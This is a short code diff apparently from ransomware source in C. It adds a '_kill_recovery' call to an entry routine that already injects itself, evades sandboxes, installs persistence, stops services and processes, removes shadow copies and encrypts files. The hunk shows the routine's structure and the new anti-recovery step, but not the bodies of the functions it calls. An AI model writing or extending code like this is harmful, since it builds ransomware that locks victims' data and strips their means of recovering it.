@@ -614,6 +614,7 @@ int _inject_self(void);
 int _is_injected(void);
 int _sandbox(void);
 int _is_forced(void);
+void _kill_recovery(void);
 void entry() {
     if (!_is_injected() && _inject_self()) ExitProcess(0);
     if (!_is_forced() && _sandbox()) ExitProcess(0);
@@ -635,7 +636,7 @@ void entry() {
             debug_mode = 1;
         }
 
-        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } if (!argz_option(argc, argv, L"nopersist")) _install_persistence(); _stop_services();
+        if (WCHAR* tf = argz_value(argc, argv, L"testfile")) { _encrypt_file(tf); ExitProcess(0); } if (!argz_option(argc, argv, L"nopersist")) _install_persistence(); _stop_services(); _kill_recovery();
         _stop_processes();
         _remove_shadows();
 
